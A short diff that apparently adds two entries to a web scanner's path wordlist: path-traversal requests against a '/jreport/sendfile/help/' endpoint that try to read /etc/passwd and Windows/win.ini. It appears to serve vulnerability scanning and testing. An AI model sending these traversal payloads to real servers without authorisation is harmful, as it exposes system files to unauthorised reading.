@@ -56,3 +56,6 @@
 /graphql
 /index.jsp
 /volume/stream/Rmx1aWc=/{{base64(
+
+/jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
+/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
